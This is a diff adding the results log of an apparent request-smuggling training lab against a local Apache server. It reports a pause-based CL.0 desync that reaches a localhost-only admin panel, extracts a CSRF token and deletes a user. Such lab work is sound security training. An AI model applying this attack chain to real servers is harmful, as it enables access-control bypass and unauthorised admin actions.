@@ -1,0 +1,14 @@
+=== Lab: Server-side pause-based request smuggling (EXPERT) ===
+Apache 2.4.52 at 127.0.0.1:6600, pause=61.0s
+
+[OK]   Login -> session cookie -- cookie=5acdc05c8c04d2e990d37be9e20e657f
+[OK]   GET /resources -> 301 redirect (pause-based vector) -- code=301 loc=http://localhost/resources/
+[OK]   GET /admin from outside -> 403 (localhost only) -- code=403
+[OK]   Smuggled GET /admin/ -> admin panel (200) reached via CL.0 desync -- response codes=[301, 200]
+[OK]   CSRF token extracted from smuggled admin panel -- csrf=42ee6bcdc66c88a5dbb56723b0dfc995
+[OK]   Smuggled POST /admin/delete/ -> carlos deleted -- codes=[301, 200]
+[OK]   Carlos removed from user list after delete -- users_body_has_carlos=False
+
+========================================
+RESULT: SOLVED (7 passed, 0 failed)
+========================================
